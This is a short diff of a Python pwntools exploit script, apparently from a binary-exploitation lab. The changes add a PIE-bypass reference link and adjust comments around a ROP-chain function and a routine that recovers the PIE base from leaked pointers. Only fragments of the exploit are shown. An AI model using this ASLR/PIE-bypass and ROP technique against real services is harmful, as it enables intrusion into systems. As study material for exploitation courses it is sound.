@@ -6,7 +6,7 @@ the offsets stay the same across runs
 
 https://pollevanhoof.be/nuggets/buffer_overflow_linux/5_PIE_bypass
 https://modzero.com/en/blog/no-leak-no-problem/
-
+https://ir0nstone.gitbook.io/notes/binexp/stack/pie
 
 '''
 from pwn import *
@@ -152,7 +152,7 @@ def ropChain(host, port,best_base, gadgets):
 		pass
 	r.close()
 
-def find_binary_base(leaked, binary_max_size=0x8000, data_offset=0x6220):
+def find_binary_base(leaked, binary_max_size=0x8000, data_offset=0x6220): # offset found in ropChain
     pointers = []
 
     # Scan raw leaked bytes for possible PIE pointers
@@ -191,7 +191,7 @@ def find_binary_base(leaked, binary_max_size=0x8000, data_offset=0x6220):
     if best_base is None:
         return None, None, pointers
 
-    # Keep this only if your mapping analysis confirms the 0x3000 layout.
+
     pie_base = best_base - 0x3000
     data_address = pie_base + data_offset
 
